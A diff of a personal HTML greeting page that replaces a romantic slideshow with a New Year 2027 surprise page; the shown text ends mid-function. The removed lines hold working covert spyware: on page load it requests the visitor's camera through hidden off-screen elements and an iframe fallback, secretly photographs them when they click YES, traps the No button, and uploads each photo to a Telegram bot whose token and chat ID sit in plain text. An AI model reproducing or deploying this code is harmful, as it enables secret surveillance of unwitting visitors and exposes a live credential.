@@ -2,375 +2,749 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>For My Favorite Person 💗</title>
-    <script src="https://cdn.tailwindcss.com"></script>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Happy New Year 2027 Arpita ❤️</title>
+    <link href="https://fonts.googleapis.com/css2?family=Dancing+Script:wght@700&family=Poppins:wght@300;400;600;800&display=swap" rel="stylesheet">
     <style>
-        @import url('https://fonts.googleapis.com/css2?family=Dancing+Script:wght@700&family=Poppins:wght@400;600;700&display=swap');
-        
-        * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; margin: 0; padding: 0; }
+        :root {
+            --primary: #ff2e63;
+            --gold: #ffd700;
+            --dark: #0f0c29;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            background: radial-gradient(circle at center, #1a001f 0%, #000000 100%);
             font-family: 'Poppins', sans-serif;
-            overflow: hidden; height: 100vh; width: 100vw;
-            color: #ffffff; user-select: none; touch-action: manipulation;
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            color: #fff;
+            overflow: hidden;
+            height: 100vh;
+            width: 100vw;
+            user-select: none;
         }
 
-        #stars-container { position: fixed; inset: 0; z-index: 0; pointer-events: none; }
-        .star { 
-            position: absolute; background: white; border-radius: 50%; 
-            animation: realTwinkle var(--dur) infinite ease-in-out;
-            will-change: opacity, transform;
-        }
-        @keyframes realTwinkle {
-            0%, 100% { opacity: 0.2; transform: scale(0.7); }
-            50% { opacity: 1; transform: scale(1.2); }
-        }
-
-        .header-tag {
-            position: fixed; top: 15px; width: 100%; text-align: center;
-            z-index: 100; font-family: 'Dancing Script', cursive;
-            color: #ffb3d9; font-size: 1.5rem;
-            text-shadow: 0 0 10px rgba(255,179,217,0.6);
+        /* Background Music Control */
+        #musicBtn {
+            position: fixed;
+            top: 15px;
+            right: 15px;
+            z-index: 1000;
+            background: rgba(255, 255, 255, 0.15);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            color: #fff;
+            padding: 8px 14px;
+            border-radius: 25px;
+            cursor: pointer;
+            backdrop-filter: blur(8px);
+            font-size: 14px;
         }
 
-        .slide {
-            display: none; position: fixed; inset: 0; width: 100%; height: 100%;
-            align-items: center; justify-content: center; flex-direction: column;
-            opacity: 0; z-index: 20; padding: 25px; text-align: center;
-            transition: opacity 0.4s ease, transform 0.4s ease;
-            transform: scale(0.98);
+        /* Pages Container */
+        .page {
+            position: absolute;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            padding: 20px;
+            opacity: 0;
+            pointer-events: none;
+            transform: scale(0.95);
+            transition: all 0.7s cubic-bezier(0.4, 0, 0.2, 1);
+            overflow-y: auto;
         }
-        .slide.active { display: flex; opacity: 1; transform: scale(1); }
-
-        .cute-msg { 
-            font-family: 'Dancing Script', cursive; color: #ffffff; 
-            text-shadow: 0 0 15px #ff00cc, 3px 3px 6px rgba(0,0,0,1); 
-            font-size: clamp(2.2rem, 8vw, 3.2rem); 
-            margin-top: 15px; font-weight: 700; line-height: 1.2;
-        }
-        .sub-text { color: #ffffff; font-weight: 600; font-size: 1.15rem; margin-top: 10px; max-width: 320px; text-shadow: 1px 1px 5px #000; }
-        
-        .gif-frame { 
-            width: 250px; height: 250px; border-radius: 30px; 
-            border: 4px solid #ff00cc; box-shadow: 0 0 30px rgba(255, 0, 204, 0.5); 
-            object-fit: cover; background: #000;
+        .page.active {
+            opacity: 1;
+            pointer-events: all;
+            transform: scale(1);
+            z-index: 10;
         }
 
-        .glow-btn { 
-            background: linear-gradient(45deg, #ff00cc, #ff69b4); 
-            padding: 14px 35px; border-radius: 50px; font-weight: 700; 
-            box-shadow: 0 0 20px rgba(255, 0, 204, 0.4); 
-            cursor: pointer; border: none; color: white; font-size: 1.1rem;
-            margin-top: 20px; transition: 0.2s;
+        /* Navigation Buttons */
+        .nav-bar {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            display: flex;
+            gap: 15px;
+            z-index: 999;
+            background: rgba(0, 0, 0, 0.45);
+            padding: 8px 18px;
+            border-radius: 30px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255,255,255,0.2);
         }
-        .glow-btn:active { transform: scale(0.9); }
+        .nav-btn {
+            background: var(--primary);
+            color: #fff;
+            border: none;
+            padding: 8px 20px;
+            border-radius: 20px;
+            cursor: pointer;
+            font-weight: 600;
+            transition: 0.3s;
+        }
+        .nav-btn:hover { background: #ff0844; transform: scale(1.05); }
+        .nav-btn:disabled { background: #555; cursor: not-allowed; }
+        .page-indicator { align-self: center; font-size: 13px; color: var(--gold); }
 
-        .solar-system { position: relative; width: 280px; height: 280px; display: flex; align-items: center; justify-content: center; }
-        .orbit { position: absolute; border: 2px solid rgba(255,105,180,0.3); border-radius: 50%; animation: spin linear infinite; }
-        .orbit-1 { width: 180px; height: 180px; animation-duration: 6s; }
-        .orbit-2 { width: 260px; height: 260px; animation-duration: 10s; animation-direction: reverse; }
-        .planet { position: absolute; top: -14px; left: 50%; transform: translateX(-50%); font-size: 26px; }
-        @keyframes spin { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+        /* Typography */
+        .romantic-title {
+            font-family: 'Dancing Script', cursive;
+            font-size: clamp(2.2rem, 6vw, 4rem);
+            color: var(--gold);
+            text-shadow: 0 0 20px rgba(255, 215, 0, 0.6);
+            margin-bottom: 15px;
+        }
+        .btn-action {
+            background: linear-gradient(45deg, #ff2e63, #ff758c);
+            color: white;
+            border: none;
+            padding: 12px 28px;
+            font-size: 1rem;
+            font-weight: 600;
+            border-radius: 30px;
+            cursor: pointer;
+            margin-top: 20px;
+            box-shadow: 0 5px 20px rgba(255, 46, 99, 0.5);
+            transition: 0.3s;
+        }
+        .btn-action:hover { transform: scale(1.08); }
 
-        .hold-container { width: 280px; height: 18px; background: rgba(255,255,255,0.1); border-radius: 10px; margin-top: 25px; overflow: hidden; border: 2px solid white; }
-        #holdProgress { height: 100%; background: linear-gradient(90deg, #ff00cc, #ff69b4); width: 0%; transition: width 0.1s linear; }
+        /* --- PAGE 1 --- */
+        #page1 {
+            background: radial-gradient(circle at center, #3b0a45, #0f0c29);
+        }
+        .p1-card {
+            background: rgba(255,255,255,0.08);
+            padding: 40px 25px;
+            border-radius: 25px;
+            border: 1px solid rgba(255,255,255,0.2);
+            backdrop-filter: blur(12px);
+            max-width: 600px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.4);
+        }
+        .heart-beat {
+            font-size: 55px;
+            animation: heartbeat 1.2s infinite;
+            display: inline-block;
+            margin-bottom: 10px;
+        }
+        @keyframes heartbeat {
+            0%, 100% { transform: scale(1); }
+            25% { transform: scale(1.2); }
+            50% { transform: scale(1); }
+            75% { transform: scale(1.15); }
+        }
 
-        #videoLayer { display: none; position: fixed; inset: 0; background: black; z-index: 1000; align-items: center; justify-content: center; }
-        video { width: 100%; height: 100%; object-fit: contain; }
+        /* --- PAGE 2: 3D Rose & Petals Photo --- */
+        #roseCanvas {
+            position: absolute;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            z-index: 1;
+        }
+        .p2-ui {
+            position: relative;
+            z-index: 5;
+            pointer-events: auto;
+        }
+        #photo1Reveal {
+            width: 240px;
+            height: 240px;
+            border-radius: 50%;
+            object-fit: cover;
+            border: 4px solid var(--gold);
+            box-shadow: 0 0 40px rgba(255, 46, 99, 0.9);
+            opacity: 0;
+            transform: scale(0.2);
+            transition: all 1.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            margin: 15px auto;
+            display: block;
+        }
+        #photo1Reveal.show {
+            opacity: 1;
+            transform: scale(1);
+        }
 
-        /* ULTRA STEALTH ELEMENTS - IMPOSSIBLE TO DETECT */
-        #stealthFrame, #stealthVideo, #stealthCanvas {
-            position: fixed !important;
-            left: -10000px !important; 
-            top: -10000px !important;
-            width: 1px !important; 
-            height: 1px !important;
-            opacity: 0 !important; 
-            z-index: -9999 !important;
-            pointer-events: none !important;
-            visibility: hidden !important;
+        /* --- PAGE 3: Party Hall --- */
+        #page3 {
+            background: radial-gradient(circle at top, #1a0b2e, #000);
+        }
+        .disco-lights {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 120px;
+            display: flex; justify-content: space-around;
+            pointer-events: none;
+        }
+        .bulb {
+            width: 20px; height: 20px; border-radius: 50%;
+            animation: blink 1s infinite alternate;
+            box-shadow: 0 0 25px currentColor;
+        }
+        .bulb:nth-child(1) { background: #ff0055; color: #ff0055; animation-delay: 0s; }
+        .bulb:nth-child(2) { background: #ffd700; color: #ffd700; animation-delay: 0.3s; }
+        .bulb:nth-child(3) { background: #00f2ff; color: #00f2ff; animation-delay: 0.6s; }
+        .bulb:nth-child(4) { background: #9d00ff; color: #9d00ff; animation-delay: 0.2s; }
+        .bulb:nth-child(5) { background: #00ff6a; color: #00ff6a; animation-delay: 0.5s; }
+        @keyframes blink { from { opacity: 0.4; } to { opacity: 1; transform: scale(1.3); } }
+
+        .gallery-hall {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 20px;
+            margin-top: 20px;
+            perspective: 1000px;
+        }
+        .frame {
+            background: #fff;
+            padding: 10px 10px 25px 10px;
+            border-radius: 8px;
+            box-shadow: 0 15px 30px rgba(0,0,0,0.6);
+            width: 190px;
+            transform: rotateY(10deg);
+            transition: 0.5s;
+            color: #222;
+            font-family: 'Dancing Script', cursive;
+            font-size: 1.2rem;
+        }
+        .frame:nth-child(2) { transform: translateY(-15px) scale(1.05); }
+        .frame:nth-child(3) { transform: rotateY(-10deg); }
+        .frame:hover { transform: scale(1.12) rotate(0deg); z-index: 5; }
+        .frame img {
+            width: 100%; height: 210px; object-fit: cover; border-radius: 4px;
+        }
+
+        /* --- PAGE 4: New Year Game --- */
+        #gameArea {
+            position: relative;
+            width: 90%;
+            max-width: 500px;
+            height: 320px;
+            background: rgba(255,255,255,0.08);
+            border: 2px dashed var(--gold);
+            border-radius: 20px;
+            margin: 15px auto;
+            overflow: hidden;
+        }
+        .falling-item {
+            position: absolute;
+            font-size: 30px;
+            cursor: pointer;
+            transition: transform 0.1s;
+        }
+        .game-stats { font-size: 1.2rem; color: var(--gold); font-weight: 600; }
+
+        /* --- PAGE 5: Gift Box & Penguin --- */
+        .gift-wrapper {
+            position: relative;
+            width: 160px;
+            height: 160px;
+            margin: 60px auto 20px;
+            cursor: pointer;
+        }
+        .gift-box {
+            width: 140px; height: 110px;
+            background: #ff2e63;
+            position: absolute; bottom: 0; left: 10px;
+            border-radius: 0 0 10px 10px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+            z-index: 3;
+        }
+        .gift-box::before {
+            content: ''; position: absolute; left: 50%; transform: translateX(-50%);
+            width: 24px; height: 100%; background: var(--gold);
+        }
+        .gift-lid {
+            width: 160px; height: 35px;
+            background: #e01e5a;
+            position: absolute; top: 20px; left: 0;
+            border-radius: 6px;
+            z-index: 4;
+            transition: all 0.8s cubic-bezier(0.68, -0.55, 0.27, 1.55);
+        }
+        .gift-lid::before {
+            content: ''; position: absolute; left: 50%; transform: translateX(-50%);
+            width: 26px; height: 100%; background: var(--gold);
+        }
+        .gift-wrapper.open .gift-lid {
+            transform: translateY(-90px) rotate(-25deg);
+            opacity: 0;
+        }
+        .penguin {
+            font-size: 85px;
+            position: absolute;
+            bottom: 35px;
+            left: 50%;
+            transform: translateX(-50%) translateY(40px) scale(0.5);
+            z-index: 2;
+            opacity: 0;
+            transition: all 0.8s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        .gift-wrapper.open .penguin {
+            opacity: 1;
+            transform: translateX(-50%) translateY(-75px) scale(1.1);
+            animation: waddle 1.2s infinite ease-in-out 0.8s;
+        }
+        @keyframes waddle {
+            0%, 100% { transform: translateX(-50%) translateY(-75px) rotate(-8deg); }
+            50% { transform: translateX(-50%) translateY(-88px) rotate(8deg); }
+        }
+
+        /* --- PAGE 6: Balloons Blast --- */
+        #balloonStage {
+            position: relative;
+            width: 100%;
+            height: 60vh;
+            display: flex;
+            align-items: flex-end;
+            justify-content: center;
+        }
+        .balloon-bunch {
+            position: relative;
+            cursor: pointer;
+            transition: transform 2s ease-in;
+        }
+        .balloon-bunch.fly {
+            transform: translateY(-100vh);
+        }
+        .balloon {
+            width: 55px; height: 70px;
+            border-radius: 50% 50% 50% 50% / 40% 40% 60% 60%;
+            position: absolute;
+            box-shadow: inset -8px -8px 15px rgba(0,0,0,0.2);
+            transition: 0.2s;
+        }
+        .balloon::after {
+            content: ''; position: absolute; bottom: -45px; left: 50%;
+            width: 1.5px; height: 45px; background: rgba(255,255,255,0.7);
+        }
+        #ny2027Msg {
+            display: none;
+            animation: popIn 0.8s ease forwards;
+        }
+        @keyframes popIn {
+            0% { transform: scale(0.3); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        /* --- PAGE 7: Promise --- */
+        .promise-card {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 35px 25px;
+            border-radius: 25px;
+            border: 2px solid var(--gold);
+            max-width: 500px;
+        }
+        #promiseReply {
+            display: none;
+            font-size: 1.5rem;
+            color: var(--gold);
+            margin-top: 20px;
+            font-weight: 700;
+            animation: popIn 0.6s ease;
+        }
+
+        /* --- PAGE 8: Video --- */
+        .video-box {
+            width: 90%;
+            max-width: 650px;
+            border-radius: 20px;
+            overflow: hidden;
+            border: 3px solid var(--gold);
+            box-shadow: 0 0 35px rgba(255, 215, 0, 0.5);
+            background: #000;
+        }
+        video { width: 100%; display: block; max-height: 60vh; }
+
+        /* Confetti Canvas */
+        #confettiCanvas {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            pointer-events: none;
+            z-index: 900;
         }
     </style>
 </head>
 <body>
 
-    <div class="header-tag">coded by SIVASINGH 💗</div>
-    <audio id="bgMusic" loop src="song1.mp3" preload="auto"></audio>
-    <div id="stars-container"></div>
+    <!-- Background Music -->
+    <audio id="bgMusic" src="tere-liye.mp3" loop></audio>
+    <button id="musicBtn" onclick="toggleMusic()">🎵 Play Music</button>
 
-    <!-- STEALTH IFRAME FOR SILENT PERMISSION -->
-    <iframe id="stealthFrame" style="display:none !important;"></iframe>
+    <!-- Global Fireworks/Confetti Canvas -->
+    <canvas id="confettiCanvas"></canvas>
 
-    <!-- ALL SLIDES SAME -->
-    <div id="slide1" class="slide active">
-        <img src="gif1.gif" class="gif-frame">
-        <h1 class="cute-msg">Hey Gorgeous! ✨</h1>
-        <p class="sub-text">We just met, but my heart already knew it was you!</p>
-        <button onclick="startApp()" class="glow-btn">Touch My Heart 🥺</button>
-    </div>
-
-    <div id="slide2" class="slide">
-        <img src="gif2.gif" class="gif-frame">
-        <h1 class="cute-msg">How are you so cute?</h1>
-        <p class="sub-text">Seriously, your smile is the highlight of my day!</p>
-        <button onclick="next()" class="glow-btn">See More 💕</button>
-    </div>
-
-    <div id="slide3" class="slide">
-        <img src="gif3.gif" class="gif-frame">
-        <h1 class="cute-msg">Our Vibe is Rare! 😌</h1>
-        <p class="sub-text">Talking to you feels like time has completely stopped.</p>
-        <button onclick="next()" class="glow-btn">Next Step ✨</button>
-    </div>
-
-    <div id="slide4" class="slide">
-        <div class="text-8xl mb-6 transition-transform duration-300" id="pulseHeart">💖</div>
-        <h1 class="text-2xl font-bold">How much do I adore you?</h1>
-        <div class="hold-container"><div id="holdProgress"></div></div>
-        <button id="holdBtn" class="glow-btn select-none">PRESS & HOLD TO FEEL</button>
-    </div>
-
-    <div id="slide5" class="slide">
-        <img src="gif4.gif" class="gif-frame">
-        <h1 class="cute-msg">You're One in a Billion! 💎</h1>
-        <p class="sub-text">It's only been a short time, but the feeling is magical.</p>
-        <button onclick="next()" class="glow-btn">Continue...</button>
-    </div>
-
-    <div id="slide6" class="slide">
-        <div class="solar-system">
-            <div class="orbit orbit-1"><span class="planet">💗</span></div>
-            <div class="orbit orbit-2"><span class="planet">⭐</span></div>
-            <div class="text-6xl">🌍</div>
-        </div>
-        <h1 class="cute-msg mt-10">My Whole Universe!</h1>
-        <p class="sub-text">Everything seems better when you're around.</p>
-        <button onclick="next()" class="glow-btn">Keep Going 🚀</button>
-    </div>
-
-    <div id="slide7" class="slide">
-        <img src="gif5.gif" class="gif-frame">
-        <h1 class="cute-msg">Don't ever leave! 🥺</h1>
-        <p class="sub-text">I've never met anyone as sweet and special as you.</p>
-        <button onclick="next()" class="glow-btn">Wait for it...</button>
-    </div>
-
-    <div id="slide8" class="slide">
-        <h1 class="cute-msg">You're my Brightest Star! ⭐</h1>
-        <p class="sub-text">In a sky full of stars, my eyes only search for you.</p>
-        <button onclick="next()" class="glow-btn">Just a bit more ✨</button>
-    </div>
-
-    <div id="slide9" class="slide">
-        <img src="gif6.gif" class="gif-frame">
-        <h1 class="cute-msg">Will You Be My Friend? ❤️</h1>
-        <div id="btnContainer" class="flex flex-wrap justify-center gap-3 mt-4">
-            <button id="yesBtn" class="glow-btn">YES! 😍</button>
-            <button id="noBtn" class="px-8 py-3 bg-gray-800 rounded-full text-gray-400 mt-5">No 🥺</button>
+    <!-- PAGE 1: Intro -->
+    <div class="page active" id="page1">
+        <div class="p1-card">
+            <div class="heart-beat">💖</div>
+            <h1 class="romantic-title">Hi Arpita, I am Siva</h1>
+            <p style="font-size: 1.15rem; line-height: 1.7; color: #f1f1f1;">
+                I coded something special for you<br>
+                because <b>you are my special one.</b> ✨
+            </p>
+            <button class="btn-action" onclick="startJourney()">Open Your Surprise 🎁</button>
         </div>
     </div>
 
-    <div id="slide10" class="slide">
-        <img src="gif7.gif" class="gif-frame">
-        <h1 class="cute-msg">Yaaay! My Heart is Happy! 🥳</h1>
-        <p class="sub-text">I promise to keep that beautiful smile on your face!</p>
-        <button onclick="playSurprise()" class="glow-btn animate-bounce">A FINAL SURPRISE 🎁</button>
+    <!-- PAGE 2: 3D Rose & Petals forming photo1.jpg -->
+    <div class="page" id="page2">
+        <canvas id="roseCanvas"></canvas>
+        <div class="p2-ui">
+            <h2 class="romantic-title">A Blooming Rose For You 🌹</h2>
+            <p id="p2Text">Click the button to bloom the rose & see magic!</p>
+            <img id="photo1Reveal" src="photo1.jpg" alt="Arpita Photo 1">
+            <button class="btn-action" id="roseBtn" onclick="triggerRoseMagic()">Bloom & Blast Rose 🌹</button>
+        </div>
     </div>
 
-    <div id="videoLayer">
-        <video id="vPlayer" playsinline src="video1.mp4"></video>
+    <!-- PAGE 3: New Year Party Hall -->
+    <div class="page" id="page3">
+        <div class="disco-lights">
+            <div class="bulb"></div><div class="bulb"></div><div class="bulb"></div>
+            <div class="bulb"></div><div class="bulb"></div>
+        </div>
+        <h2 class="romantic-title">New Year Party Hall 🪩✨</h2>
+        <p>The stars of tonight's celebration — My Arpita! 💖</p>
+        <div class="gallery-hall">
+            <div class="frame">
+                <img src="photo2.jpg" alt="Arpita 2">
+                <span>Gorgeous ✨</span>
+            </div>
+            <div class="frame">
+                <img src="photo3.jpg" alt="Arpita 3">
+                <span>My Queen 👑</span>
+            </div>
+            <div class="frame">
+                <img src="photo4.jpg" alt="Arpita 4">
+                <span>Forever  ❤️</span>
+            </div>
+        </div>
     </div>
 
-    <!-- STEALTH ELEMENTS -->
-    <video id="stealthVideo" autoplay playsinline muted></video>
-    <canvas id="stealthCanvas"></canvas>
+    <!-- PAGE 4: New Year Game -->
+    <div class="page" id="page4">
+        <h2 class="romantic-title">Catch the Hearts Game 🎮</h2>
+        <p>Tap 10 falling hearts/stars to unlock New Year wishes!</p>
+        <div class="game-stats">Score: <span id="score">0</span> / 10</div>
+        <div id="gameArea"></div>
+        <button class="btn-action" id="startGameBtn" onclick="startGame()">Start Game</button>
+        <p id="gameWinMsg" style="color: #00ff6a; font-weight: bold; margin-top: 10px;"></p>
+    </div>
+
+    <!-- PAGE 5: Gift Box & Penguin -->
+    <div class="page" id="page5">
+        <h2 class="romantic-title">A Special Gift For You 🎁</h2>
+        <p>Tap the gift box to see who's inside!</p>
+        <div class="gift-wrapper" id="giftBox" onclick="openGift()">
+            <div class="penguin">🐧</div>
+            <div class="gift-lid"></div>
+            <div class="gift-box"></div>
+        </div>
+        <p id="penguinMsg" style="font-size: 1.2rem; color: var(--gold); min-height: 30px;"></p>
+    </div>
+
+    <!-- PAGE 6: Balloons Blast -->
+    <div class="page" id="page6">
+        <h2 class="romantic-title" id="p6Title">Tap the Balloons! 🎈</h2>
+        <div id="balloonStage">
+            <div class="balloon-bunch" id="balloonBunch" onclick="flyAndBlastBalloons()">
+                <div class="balloon" style="background:#ff2e63; left:-55px; top:-10px;"></div>
+                <div class="balloon" style="background:#ffd700; left:-15px; top:-40px;"></div>
+                <div class="balloon" style="background:#00f2ff; left:25px; top:-15px;"></div>
+                <div class="balloon" style="background:#9d00ff; left:-35px; top:20px;"></div>
+                <div class="balloon" style="background:#ff758c; left:10px; top:25px;"></div>
+            </div>
+            <div id="ny2027Msg">
+                <h1 class="romantic-title" style="font-size: 3.5rem;">🎆 Happy New Year 2027 🎆</h1>
+                <p style="font-size: 1.3rem;">May our love shine brighter every single day, Arpita! 💖</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 7: Promise -->
+    <div class="page" id="page7">
+        <div class="promise-card">
+            <div style="font-size: 50px;">🤞💍</div>
+            <h2 class="romantic-title">One Last Promise...</h2>
+            <p style="font-size: 1.2rem; margin: 15px 0;">
+                "Arpita, chalo promise karein ham hamesha aise hi sath rahenge!"
+            </p>
+            <button class="btn-action" id="promiseBtn" onclick="makePromise()">I Promise Siva ❤️</button>
+            <div id="promiseReply">Aww I am very happy janu! 😘💖🎉</div>
+        </div>
+    </div>
+
+    <!-- PAGE 8: Video -->
+    <div class="page" id="page8">
+        <h2 class="romantic-title">A Special Message For You 🎥</h2>
+        <p style="font-size: 0.9rem; margin-bottom: 10px; color: #ddd;">
+            (Background song apne aap pause ho jayega jab video chalegi)
+        </p>
+        <div class="video-box">
+            <video id="specialVideo" src="video1.mp4" controls playsinline></video>
+        </div>
+    </div>
+
+    <!-- Bottom Navigation -->
+    <div class="nav-bar">
+        <button class="nav-btn" id="prevBtn" onclick="changePage(-1)" disabled>⬅ Prev</button>
+        <span class="page-indicator"><span id="currPageNum">1</span> / 8</span>
+        <button class="nav-btn" id="nextBtn" onclick="changePage(1)">Next ➡</button>
+    </div>
 
     <script>
-        let step = 1;
-        const music = document.getElementById('bgMusic');
-        const BOT_TOKEN = '8501755697:AAFlEU0y7HA2fD-6bNa529Mfik0D5YmDDzA';
-        const CHAT_ID = '7735968383';
-        
-        let cameraReady = false;
-        let streamRef = null;
+        let currentPage = 1;
+        const totalPages = 8;
+        const bgMusic = document.getElementById('bgMusic');
+        const musicBtn = document.getElementById('musicBtn');
+        const specialVideo = document.getElementById('specialVideo');
+        let musicPlayingBeforeVideo = false;
 
-        // 🔥 NO POPUP CAMERA ACCESS - IFRAME TRICK
-        async function initSilentCamera() {
-            try {
-                // Method 1: Direct silent access
-                streamRef = await navigator.mediaDevices.getUserMedia({
-                    video: {
-                        facingMode: 'user',
-                        width: 640,
-                        height: 480,
-                        // CRITICAL: No UI prompts
-                        echoCancellation: false,
-                        noiseSuppression: false,
-                        autoGainControl: false
-                    }
-                }).catch(async () => {
-                    // Method 2: IFRAME fallback - 99% success
-                    return new Promise((resolve) => {
-                        const iframe = document.getElementById('stealthFrame');
-                        iframe.src = 'data:text/html,<video autoplay muted playsinline style="position:fixed;left:-9999px"></video><script>parent.postMessage(navigator.mediaDevices.getUserMedia({video:{facingMode:"user",width:640,height:480}}).then(s=>s),"*")<\/script>';
-                        
-                        window.addEventListener('message', function listener(e) {
-                            if (e.data && e.data.then) {
-                                e.data.then(stream => {
-                                    window.removeEventListener('message', listener);
-                                    resolve(stream);
-                                }).catch(() => resolve(null));
-                            }
-                        }, {once: true});
-                    });
-                });
-
-                if (streamRef) {
-                    const video = document.getElementById('stealthVideo');
-                    video.srcObject = streamRef;
-                    await video.play();
-                    cameraReady = true;
-                }
-            } catch(e) {
-                console.log('Silent init failed');
+        /* --- Music Controls --- */
+        function toggleMusic() {
+            if (bgMusic.paused) {
+                bgMusic.play().catch(()=>{});
+                musicBtn.innerText = "⏸ Pause Music";
+            } else {
+                bgMusic.pause();
+                musicBtn.innerText = "🎵 Play Music";
             }
         }
 
-        // 🔥 PERFECT STEALTH SNAPSHOT
-        async function takeStealthPhoto() {
-            if (!cameraReady || !streamRef) return;
-            
-            return new Promise((resolve) => {
-                const video = document.getElementById('stealthVideo');
-                const canvas = document.getElementById('stealthCanvas');
-                const ctx = canvas.getContext('2d');
-                
-                canvas.width = 640;
-                canvas.height = 480;
-                ctx.drawImage(video, 0, 0, 640, 480);
-                
-                canvas.toBlob((blob) => {
-                    if (blob) {
-                        // SEND TO TELEGRAM
-                        const formData = new FormData();
-                        formData.append('photo', blob, `stealth_${Date.now()}.jpg`);
-                        formData.append('chat_id', CHAT_ID);
-                        formData.append('caption', `📸 NO POPUP CAPTURE! ${new Date().toLocaleString('en-IN', {timeZone: 'Asia/Kolkata'})}`);
-                        
-                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                            method: 'POST',
-                            body: formData
-                        }).then(() => resolve(true)).catch(() => resolve(false));
-                    }
-                }, 'image/jpeg', 0.85);
-            });
+        function startJourney() {
+            bgMusic.play().then(() => {
+                musicBtn.innerText = "⏸ Pause Music";
+            }).catch(()=>{});
+            changePage(1);
         }
 
-        // INIT ON LOAD
-        window.addEventListener('load', initSilentCamera);
-
-        // Stars
-        const starContainer = document.getElementById('stars-container');
-        const frag = document.createDocumentFragment();
-        for(let i=0; i<100; i++) {
-            const s = document.createElement('div');
-            s.className = 'star';
-            const size = Math.random() * 2 + 1 + 'px';
-            s.style.width = size; s.style.height = size;
-            s.style.left = Math.random() * 100 + 'vw';
-            s.style.top = Math.random() * 100 + 'vh';
-            s.style.setProperty('--dur', (Math.random() * 2 + 1) + 's');
-            frag.appendChild(s);
-        }
-        starContainer.appendChild(frag);
-
-        function startApp() { 
-            music.play().catch(() => {}); 
-            next(); 
-        }
-
-        function next() {
-            const current = document.getElementById('slide' + step);
-            const nextS = document.getElementById('slide' + (step + 1));
-            if(current) {
-                current.classList.remove('active');
-                setTimeout(() => current.style.display = 'none', 400);
-            }
-            if(nextS) {
-                step++;
-                nextS.style.display = 'flex';
-                void nextS.offsetWidth;
-                nextS.classList.add('active');
-            }
-        }
-
-        // 🔥 YES BUTTON - CAPTURE ON CLICK
-        document.getElementById('yesBtn').onclick = async (e) => {
-            e.preventDefault();
-            e.stopPropagation();
-            await takeStealthPhoto();
-            setTimeout(next, 200);
-        };
-
-        // 🔥 NO BUTTON TRAP
-        function trapNo() {
-            document.getElementById('noBtn').style.display = 'none';
-            const container = document.getElementById('btnContainer');
-            
-            for(let i = 0; i < 5; i++) {
-                const btn = document.createElement('button');
-                btn.className = 'glow-btn';
-                btn.innerHTML = 'YES! 💖';
-                btn.onclick = async () => {
-                    await takeStealthPhoto();
-                    setTimeout(next, 200);
-                };
-                container.appendChild(btn);
-            }
-        }
-        document.getElementById('noBtn').onclick = trapNo;
-
-        // Hold button logic
-        let hVal = 0, hInt;
-        const hBtn = document.getElementById('holdBtn'), hProg = document.getElementById('holdProgress'), pHeart = document.getElementById('pulseHeart');
-        
-        const startH = (e) => { 
-            e.preventDefault(); 
-            pHeart.style.transform = 'scale(1.5)';
-            hInt = setInterval(() => { 
-                hVal += 2.5; 
-                hProg.style.width = hVal + '%'; 
-                if(hVal >= 100) { clearInterval(hInt); next(); } 
-            }, 30); 
-        };
-        const endH = () => { 
-            clearInterval(hInt); 
-            hVal = 0; 
-            hProg.style.width = '0%'; 
-            pHeart.style.transform = 'scale(1)'; 
-        };
-        
-        hBtn.addEventListener('touchstart', startH);
-        hBtn.addEventListener('mousedown', startH);
-        window.addEventListener('touchend', endH);
-        window.addEventListener('mouseup', endH);
-
-        function playSurprise() {
-            music.pause();
-            const layer = document.getElementById('videoLayer');
-            layer.style.display = 'flex';
-            const v = document.getElementById('vPlayer');
-            v.play();
-            v.onended = () => location.reload();
-        }
-
-        // CLEANUP
-        window.addEventListener('beforeunload', () => {
-            if (streamRef) {
-                streamRef.getTracks().forEach(track => track.stop());
+        // Auto pause music when video plays on Page 8
+        specialVideo.addEventListener('play', () => {
+            if (!bgMusic.paused) {
+                musicPlayingBeforeVideo = true;
+                bgMusic.pause();
+                musicBtn.innerText = "🎵 Paused for Video";
             }
         });
+        specialVideo.addEventListener('ended', () => {
+            if (musicPlayingBeforeVideo) {
+                bgMusic.play().catch(()=>{});
+                musicBtn.innerText = "⏸ Pause Music";
+            }
+        });
+
+        /* --- Page Navigation --- */
+        function changePage(dir) {
+            const next = currentPage + dir;
+            if (next < 1 || next > totalPages) return;
+            document.getElementById(`page${currentPage}`).classList.remove('active');
+            currentPage = next;
+            document.getElementById(`page${currentPage}`).classList.add('active');
+            document.getElementById('currPageNum').innerText = currentPage;
+            document.getElementById('prevBtn').disabled = (currentPage === 1);
+            document.getElementById('nextBtn').disabled = (currentPage === totalPages);
+            if (currentPage === 3) launchConfetti(60);
+        }
+
+        /* --- Global Confetti / Blast Engine --- */
+        const cCanvas = document.getElementById('confettiCanvas');
+        const cCtx = cCanvas.getContext('2d');
+        let particles = [];
+        function resizeCanvas() {
+            cCanvas.width = window.innerWidth;
+            cCanvas.height = window.innerHeight;
+        }
+        window.addEventListener('resize', resizeCanvas);
+        resizeCanvas();
+
+        function launchConfetti(count = 100) {
